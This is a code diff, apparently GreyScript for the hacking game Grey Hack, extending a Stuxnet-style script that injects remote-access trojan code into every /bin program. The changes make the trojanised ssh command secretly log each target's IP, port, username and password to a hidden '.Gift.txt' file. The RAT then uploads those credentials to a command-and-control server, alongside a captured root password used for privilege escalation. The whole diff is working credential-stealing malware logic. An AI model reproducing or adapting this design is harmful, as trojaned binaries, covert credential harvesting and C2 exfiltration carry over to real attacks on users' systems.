@@ -10,9 +10,10 @@ SERVER_STORAGE_DIR = "/root"
 SERVER_CMD_NAME = "cmd"
 SERVER_BOTS_DIR_NAME = "bots" // dir name to save ip files in
 SERVER_HASHES_FILE = "hashes" // target root hashes get uploaded here if manual decryption necessary
+SERVER_SSH_CRED_FILE = "ssh_creds" // target root hashes get uploaded here if manual decryption necessary
 HOST_STORAGE_DIR = "/home/guest/Desktop" // Location to store following files
 HOST_BUILD_NAME = ".x.src" // File name to save bin src as while overwriting
-HOST_PASSWD_NAME = ".Gift.txt" // File name to save root password to
+HOST_HIDDEN_FILE_NAME = ".Gift.txt" // File name to save root password to
 RATE_LIMIT = 5
 
 command = {}
@@ -293,7 +294,20 @@ if params.len == 3 then port = params[2].to_int
 if typeof(port) != ""number"" then exit(""Invalid port: "" + port)
 print(""Connecting..."")
 shell = get_shell.connect_service(params[1], port, user, password, ""ssh"")
-if shell then shell.start_terminal"
+
+if shell then
+	// ---
+	// Save ssh credentials to hidden file
+	// Rat code will send it to the server next time it runs
+	hiddenFile = get_shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
+	if hiddenFile and hiddenFile.content.indexOf(params[1]) == null then
+		entry = [params[1], port, user, password].join(""::"")
+		hiddenFile.set_content(hiddenFile.content + ""\n"" + entry)		
+	end if
+	// ---
+
+	shell.start_terminal
+end if"
 
 command["chgrp"] = "//command: chgrp
 if params.len < 2 or (params.len == 3 and params[0] != ""-R"") then exit(command_info(""chgrp_usage""))
@@ -457,13 +471,17 @@ else
 
   // ---
   // Save root password to hidden file
-  passFile = shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_PASSWD_NAME + """)
-  if not passFile then
-    shell.host_computer.touch(""" + HOST_STORAGE_DIR + """, """ + HOST_PASSWD_NAME + """)
-    passFile = shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_PASSWD_NAME + """)
+  hiddenFile = shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
+  if not hiddenFile then
+    shell.host_computer.touch(""" + HOST_STORAGE_DIR + """, """ + HOST_HIDDEN_FILE_NAME + """)
+    hiddenFile = shell.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
   end if
-  if passFile and passFile.has_permission(""w"") then
-    passFile.set_content(inputPass)
+  if hiddenFile and hiddenFile.has_permission(""w"") then
+		newContent = inputPass
+		if hiddenFile.content.split(""\n"").len > 1 then
+			newContent = newContent + ""\n"" + hiddenFile.content.split(""\n"")[1:].join(""\n"")
+		end if
+    hiddenFile.set_content(newContent)
   end if
   // ---
 
@@ -710,24 +728,52 @@ runRat = function(ip, port, user, pass)
 	if not get_router then return
   host = get_shell
   rootPass = null
+	newCreds = []
 
   // Check for saved root password to escalate shell
-  rootPassFile = host.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_PASSWD_NAME + """)
-  if rootPassFile and rootPassFile.content.trim.len then
-    rootShell = get_shell(""root"", rootPassFile.content.trim)
+  hiddenFile = host.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
+  if hiddenFile and hiddenFile.content.trim.len then
+    rootShell = get_shell(""root"", hiddenFile.content.split(""\n"")[0])
     if rootShell then
-      rootPass = rootPassFile.content.trim
+      rootPass = hiddenFile.content.split(""\n"")[0]
       host = rootShell
     end if
+
+		if hiddenFile.content.split(""\n"").len > 1 then
+			// Grab any new SSH credentials from the file if there are any
+			for line in hiddenFile.content.split(""\n"")[1:]
+				split = line.split(""::"")
+				if split.len == 4 then newCreds.push(line)
+			end for
+			// Clear these SSH creds from the file
+			if rootPass then
+				hiddenFile.set_content(rootPass)
+			else
+				hiddenFile.set_content("""")
+			end if
+		end if
   end if
 
   // Connect to command and control server
   server = getHiddenServerShell(host, ip, port, user, pass)
   if not server then return //TODO: Destroy all bots if server gets taken down???
 
+	if newCreds.len then
+		// Add entry to file on server
+		server.host_computer.touch(""" + SERVER_STORAGE_DIR + """, """ + SERVER_SSH_CRED_FILE + """)
+		sshCredFile = server.host_computer.File(""" + SERVER_STORAGE_DIR + "/" + SERVER_SSH_CRED_FILE + """)
+		if sshCredFile then
+			knownCreds = sshCredFile.content.split(""\n"")
+			for cred in newCreds
+				if knownCreds.indexOf(cred) == null then knownCreds.push(cred)
+			end for
+			sshCredFile.set_content(knownCreds.join(""\n""))
+		end if
+	end if
+
 	userIp = get_router.public_ip
 	command = null
-	restoreRootPassFile = false
+	restoreHiddenFile = false
 
   botFile = server.host_computer.File(""" + SERVER_STORAGE_DIR + "/" + SERVER_BOTS_DIR_NAME + "/" + """ + userIp)
 	
@@ -743,7 +789,8 @@ runRat = function(ip, port, user, pass)
 			newFirstLine = newFirstLine + ""::"" + dateAndRootPass[1]
 			// Correct root pass was not found on host, but one is on server. Restore the file
 			// If server has the wrong one, it will soon get overwritten on next sudo -s
-			restoreRootPassFile = true
+			restoreHiddenFile = true
+			rootPass = dateAndRootPass[1]
 		end if
     
 		// Get new command if available
@@ -778,11 +825,11 @@ runRat = function(ip, port, user, pass)
 		botFile.set_content(newEntry.join(""::""))
 	end if
 
-	if restoreRootPassFile then
+	if restoreHiddenFile then
 		// Replace hidden file with root pass
-		host.host_computer.touch(""" + HOST_STORAGE_DIR + """, """ + HOST_PASSWD_NAME + """)
-		rootPassFile = host.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_PASSWD_NAME + """)
-		if rootPassFile then rootPassFile.set_content(rootPass)
+		host.host_computer.touch(""" + HOST_STORAGE_DIR + """, """ + HOST_HIDDEN_FILE_NAME + """)
+		hiddenFile = host.host_computer.File(""" + HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME + """)
+		if hiddenFile then hiddenFile.set_content(rootPass)
 	end if
 
 	if not command then return
@@ -843,7 +890,7 @@ init = function()
 
   // Do nothing if passwd file has been created
   // Means bins have already been injected
-  passFile = lcomputer.File(HOST_STORAGE_DIR + "/" + HOST_PASSWD_NAME)
+  passFile = lcomputer.File(HOST_STORAGE_DIR + "/" + HOST_HIDDEN_FILE_NAME)
   if passFile then return
 
   // Inject all /bin programs with above rat code
@@ -859,14 +906,14 @@ init = function()
     	scbuild.set_content(ratCode+"\n"+command[key])
 		end if
     lshell.build("/bin/tmp/"+key+".src","/bin")
-    scbuild.set_content("")
+    // scbuild.set_content("")
   end for
 
-  lcomputer.File("/bin/tmp").delete
+  // lcomputer.File("/bin/tmp").delete
 
   // Create hidden passsword file to know bins have been overwritten
   // Infected sudo command will then populate this file for rat priv esc
-  lcomputer.touch(HOST_STORAGE_DIR, HOST_PASSWD_NAME)
+  lcomputer.touch(HOST_STORAGE_DIR, HOST_HIDDEN_FILE_NAME)
 end function
 
 emulateStux()
